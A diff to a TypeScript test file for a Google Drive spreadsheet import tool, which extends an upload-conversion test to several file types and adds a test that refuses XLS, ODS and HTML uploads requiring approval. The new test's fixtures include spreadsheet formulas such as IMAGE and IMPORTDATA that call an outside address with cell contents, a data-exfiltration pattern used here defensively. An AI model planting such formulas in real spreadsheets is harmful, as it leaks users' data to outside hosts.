@@ -111,7 +111,7 @@ const drive = (options: { mimeType?: string; tooLarge?: boolean } = {}) => {
     status: 500,
   });
   const changes = () => asked.filter((each) => each.id !== getFile.id);
-  return { changes, run, sent };
+  return { asked, changes, run, sent };
 };
 
 test("xlsx and pdf come from Drive's download, csv of the first tab from Drive's read", async () => {
@@ -196,35 +196,70 @@ test("an export of something that is not a Google Sheet is refused before downlo
   assert.deepEqual(changes(), []);
 });
 
-test("a file becomes a new Google Sheet through Drive's converting upload", async () => {
-  const { changes, run } = drive();
-  const made = await run(
-    call(importSpreadsheet, {
-      account: "work",
-      base64: "aXRlbSxjb3N0",
-      content_type: "text/csv",
-      folder_id: "folderB",
-      title: "Costs",
-    })
-  );
-  assert.ok(made._tag === "Success");
-  assert.deepEqual(made.success, {
-    spreadsheet_id: "newSheet1",
-    url: "https://docs.google.com/spreadsheets/d/newSheet1/edit",
-  });
-  assert.deepEqual(changes(), [
-    {
-      id: uploadFile.id,
-      input: {
+test.each(["text/csv", "text/tab-separated-values", XLSX])(
+  "a file of type %s becomes a new Google Sheet through Drive's converting upload, which reads it through",
+  async (content_type) => {
+    const { changes, run } = drive();
+    const made = await run(
+      call(importSpreadsheet, {
         account: "work",
         base64: "aXRlbSxjb3N0",
-        content_type: "text/csv",
-        convert_to: "spreadsheet",
-        name: "Costs",
-        parent_id: "folderB",
+        content_type,
+        folder_id: "folderB",
+        title: "Costs",
+      })
+    );
+    assert.ok(made._tag === "Success");
+    assert.deepEqual(made.success, {
+      spreadsheet_id: "newSheet1",
+      url: "https://docs.google.com/spreadsheets/d/newSheet1/edit",
+    });
+    assert.deepEqual(changes(), [
+      {
+        id: uploadFile.id,
+        input: {
+          account: "work",
+          base64: "aXRlbSxjb3N0",
+          content_type,
+          convert_to: "spreadsheet",
+          name: "Costs",
+          parent_id: "folderB",
+        },
       },
-    },
-  ]);
+    ]);
+  }
+);
+
+test("a file Drive does not read through is refused whatever is in it, since a formula in one may fetch an address", async () => {
+  const { asked, run } = drive();
+  // =IMAGE(…) and =IMPORTDATA(…) in cells, and a defined name that holds one: none of them is
+  // looked for, so nothing of the kind has to be found.
+  for (const held of [
+    '<c r="A1"><f>IMAGE("https://example.com/?x="&amp;B1)</f></c>',
+    '<c r="A1"><f>IMPORTDATA("https://example.com/")</f></c>',
+    '<definedName name="total">IMAGE("https://example.com/")</definedName>',
+    '<c r="A1"><v>1</v></c>',
+  ]) {
+    for (const content_type of [
+      "application/vnd.ms-excel",
+      "application/vnd.oasis.opendocument.spreadsheet",
+      "text/html",
+    ]) {
+      // oxlint-disable-next-line no-await-in-loop -- one after the other, so each is seen alone
+      const refused = await run(
+        call(importSpreadsheet, {
+          base64: Buffer.from(`PK\u0003\u0004${held}`).toString("base64"),
+          content_type,
+        })
+      );
+      assert.ok(refused._tag === "Failure");
+      assert.match(
+        String(refused.failure),
+        /google-drive::files::copy-any, which needs the person's approval/u
+      );
+    }
+  }
+  assert.deepEqual(asked, []);
 });
 
 test("importing into an existing spreadsheet checks it, then fails with NotOffered naming the route", async () => {
@@ -237,7 +272,7 @@ test("importing into an existing spreadsheet checks it, then fails with NotOffer
     })
   );
   assert.ok(result._tag === "Failure" && result.failure instanceof NotOffered);
-  assert.match(result.failure.route, /google-sheets::tabs::copy/u);
+  assert.match(result.failure.route, /google-sheets::tabs::copy-any/u);
   assert.deepEqual(changes(), []);
 });
 
